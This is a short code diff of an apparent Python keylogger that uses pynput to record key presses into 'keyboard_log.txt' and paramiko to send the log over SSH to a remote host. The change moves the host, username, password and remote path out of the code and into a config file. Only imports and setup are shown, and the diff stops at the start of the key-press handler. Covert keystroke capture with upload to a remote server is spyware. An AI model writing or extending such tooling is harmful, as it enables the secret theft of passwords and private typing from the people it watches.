@@ -1,15 +1,20 @@
 import subprocess
 import time
 import sys
+import configparser
 from pathlib import Path
 from pynput import keyboard
 import paramiko
 
+config = configparser.ConfigParser()
+config.read("config.txt")
+
 log_file = "keyboard_log.txt"
-remote_file = "/example/directory/keyboard_log.txt"
-host = "example_ip"
-username = "example"
-password = "example"
+remote_file = config["SSH"]["remote_file"]
+host = config["SSH"]["host"]
+username = config["SSH"]["username"]
+password = config["SSH"]["password"]
+
 running = True
 
 def on_press(key):
